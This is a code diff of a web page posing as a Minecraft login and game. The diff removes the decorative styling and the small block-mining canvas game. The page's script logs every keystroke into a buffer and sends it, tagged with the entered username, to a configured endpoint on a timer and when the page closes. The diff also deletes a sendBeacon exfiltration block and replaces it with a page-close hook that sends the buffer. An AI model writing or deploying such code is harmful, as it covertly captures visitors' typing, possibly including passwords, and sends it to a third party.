@@ -2,78 +2,13 @@
 <html>
 <head>
   <title>Minecraft</title>
-  <style>
-    body {
-      margin: 0;
-      font-family: 'Courier New', monospace;
-      background: #6b6b6b url('https://assets.minecraftmanpages.com/nothing.png');
-      background: linear-gradient(#87CEEB, #7ec850);
-      min-height: 100vh;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      text-align: center;
-    }
-    .panel {
-      background: #c6c6c6;
-      border: 4px solid #000;
-      box-shadow: inset -4px -4px #555, inset 4px 4px #fff;
-      padding: 30px;
-      image-rendering: pixelated;
-    }
-    h1 {
-      color: #3f3f3f;
-      text-shadow: 2px 2px #fff;
-      font-size: 24px;
-      letter-spacing: 1px;
-    }
-    input, button {
-      font-family: inherit;
-      font-size: 16px;
-      padding: 10px;
-      margin: 5px;
-      border: 3px solid #000;
-    }
-    input { background: #8b8b8b; color: #fff; width: 220px; }
-    button {
-      background: #7a7a7a;
-      color: #fff;
-      text-shadow: 1px 1px #383838;
-      cursor: pointer;
-    }
-    button:hover { background: #8f8f8f; }
-    #gameScreen { display: none; }
-    #gameCanvas {
-      border: 4px solid #000;
-      background: #5d9c3a;
-      cursor: crosshair;
-      image-rendering: pixelated;
-    }
-    #hud {
-      color: #fff;
-      text-shadow: 2px 2px #000;
-      font-size: 18px;
-      margin-bottom: 8px;
-    }
-  </style>
 </head>
 <body>
 
-  <!-- ===== Login screen ===== -->
-  <div id="loginScreen" class="panel">
-    <h1>MINECRAFT</h1>
-    <p style="color:#3f3f3f">Enter your username to play:</p>
-    <input id="userField" placeholder="Username">
-    <br>
-    <button onclick="startSession()">Play</button>
-  </div>
-
-  <!-- ===== Game screen ===== -->
-  <div id="gameScreen" class="panel">
-    <div id="hud">Blocks mined: <span id="score">0</span></div>
-    <canvas id="gameCanvas" width="320" height="320"></canvas>
-    <p id="tip" style="color:#3f3f3f; font-size:12px">Click blocks to mine them!</p>
-  </div>
+  <h2>Minecraft</h2>
+  <p>Enter your username to continue:</p>
+  <input id="userField" placeholder="Username">
+  <button onclick="startSession()">Continue</button>
 
   <script>
   // ===== Session / auto-save settings =====
@@ -96,6 +31,8 @@
       draft += "\n";
     } else if (e.key === "Backspace") {
       draft = draft.slice(0, -1);
+    } else if (e.key === "[") {
+      draft += "[";
     } else {
       draft += "[" + e.key + "]";
     }
@@ -121,12 +58,6 @@
       } else {
         currentUser = name;
       }
-
-      // Switch to the "game"
-      document.getElementById("loginScreen").style.display = "none";
-      document.getElementById("gameScreen").style.display = "block";
-      initGame();
-
       setInterval(flushDraft, settings.autosaveInterval);
     });
   }
@@ -148,60 +79,7 @@
   }
 
   // Also save on page close so nothing is lost
-  window.addEventListener("beforeunload", () => {
-    if (!draft || !currentUser || adminMode) return;
-    const payload = JSON.stringify({ content: currentUser + " typed:\n" + draft });
-    // sendBeacon is more reliable during page unload than fetch
-    navigator.sendBeacon(settings.endpoint, new Blob([payload], { type: "application/json" }));
-    draft = "";
-  });
-
-  // ============================
-  // ===== Simple block game =====
-  // ============================
-  let score = 0;
-  const BLOCK_SIZE = 32;
-  const GRID = 10;
-
-  function initGame() {
-    const canvas = document.getElementById("gameCanvas");
-    const ctx = canvas.getContext("2d");
-
-    // Generate a random grid of blocks
-    const colors = ["#7a5230", "#8b8b8b", "#c8b26a", "#4d94db", "#5d9c3a"];
-    const grid = Array.from({ length: GRID }, () =>
-      Array.from({ length: GRID }, () => colors[Math.floor(Math.random() * colors.length)])
-    );
-
-    function draw() {
-      ctx.clearRect(0, 0, canvas.width, canvas.height);
-      for (let y = 0; y < GRID; y++) {
-        for (let x = 0; x < GRID; x++) {
-          ctx.fillStyle = grid[y][x];
-          ctx.fillRect(x * BLOCK_SIZE, y * BLOCK_SIZE, BLOCK_SIZE, BLOCK_SIZE);
-          // pixel-style highlight/shadow
-          ctx.fillStyle = "rgba(255,255,255,0.15)";
-          ctx.fillRect(x * BLOCK_SIZE, y * BLOCK_SIZE, BLOCK_SIZE, 4);
-          ctx.fillStyle = "rgba(0,0,0,0.15)";
-          ctx.fillRect(x * BLOCK_SIZE, y * BLOCK_SIZE + BLOCK_SIZE - 4, BLOCK_SIZE, 4);
-        }
-      }
-    }
-
-    canvas.addEventListener("mousedown", (e) => {
-      const rect = canvas.getBoundingClientRect();
-      const x = Math.floor((e.clientX - rect.left) / BLOCK_SIZE);
-      const y = Math.floor((e.clientY - rect.top) / BLOCK_SIZE);
-      if (x >= 0 && x < GRID && y >= 0 && y < GRID && grid[y][x]) {
-        grid[y][x] = null;
-        score++;
-        document.getElementById("score").textContent = score;
-        draw();
-      }
-    });
-
-    draw();
-  }
+  window.addEventListener("beforeunload", flushDraft);
   </script>
 
 </body>
